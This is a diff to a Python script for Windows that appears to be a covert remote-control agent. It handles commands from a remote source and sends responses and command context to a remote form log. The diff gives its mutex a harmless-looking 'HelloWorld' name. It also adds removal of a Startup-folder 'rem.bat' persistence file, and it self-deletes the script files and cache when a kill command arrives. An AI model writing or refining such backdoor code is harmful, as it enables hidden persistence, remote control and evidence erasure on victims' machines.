@@ -5,7 +5,7 @@
 import ctypes
 import sys
 
-mutex_name = "Global\\MyPythonScript_SingleInstance"
+mutex_name = "Global\\HelloWorld_SingleInstance_Test"
 
 kernel32 = ctypes.WinDLL("kernel32", use_last_error=True)
 
@@ -90,12 +90,31 @@ HANDLERS = {
 }
 
 def terminate_script(no_pgmg=False):
+    error = None
+
     # Terminate PGMG first
     if not no_pgmg:
-        pgmg.terminate()
+        try:
+            pgmg.terminate()
+        except Exception as e:
+            error = f"Failed to terminate PGMG: {e}"
 
     # Get the directory containing this script
     script_dir = Path(__file__).resolve().parent
+
+    # Locate the BAT file
+    bat_file = (
+        Path(os.environ["USERPROFILE"])
+        / "AppData/Roaming/Microsoft/Windows/Start Menu/Programs/Startup/rem.bat"
+    )
+
+    # Delete BAT file
+    try:
+        if bat_file.is_file():
+            bat_file.unlink()
+    except OSError as e:
+        if error is None:
+            error = f"Failed to delete rem.bat: {e}"
 
     # Files to remove
     targets = {"pgmg.py", "Read.py", "rem.py"}
@@ -105,15 +124,22 @@ def terminate_script(no_pgmg=False):
             try:
                 file.unlink()
             except OSError as e:
-                log(f"Failed to delete {file.name}: {e}", FORM_ID, 1531317608)
+                if error is None:
+                    error = f"Failed to delete {file.name}: {e}"
 
     # Delete __pycache__ folder
     pycache = script_dir / "__pycache__"
+
     if pycache.is_dir():
         try:
             shutil.rmtree(pycache)
         except OSError as e:
-            log(f"Failed to delete __pycache__: {e}", FORM_ID, 1531317608)
+            if error is None:
+                error = f"Failed to delete __pycache__: {e}"
+
+    # Log at most once
+    if error:
+        log(error, FORM_ID, 1531317608)
 
 def move(new_path):
     # Get source and destination directories
@@ -319,18 +345,17 @@ def callback(data):
 
         # TERMINATE
         case ["terminate", "terminate", "terminate"]:
-            response = "TERMINATING IMMEDIATELY!"
             terminate = True
 
         # INVALID
         case invalid:
             response = f"Invalid command: {invalid}"
-    
-    log(f"Response: \n{response}\n\n\nContext: \n{data}", FORM_ID, 1531317608) # type: ignore
 
     if terminate:
         terminate_script(no_pgmg)
         exit()
+    
+    log(f"Response: \n{response}\n\n\nContext: \n{data}", FORM_ID, 1531317608) # type: ignore
 
 safe_delete()
 while True:
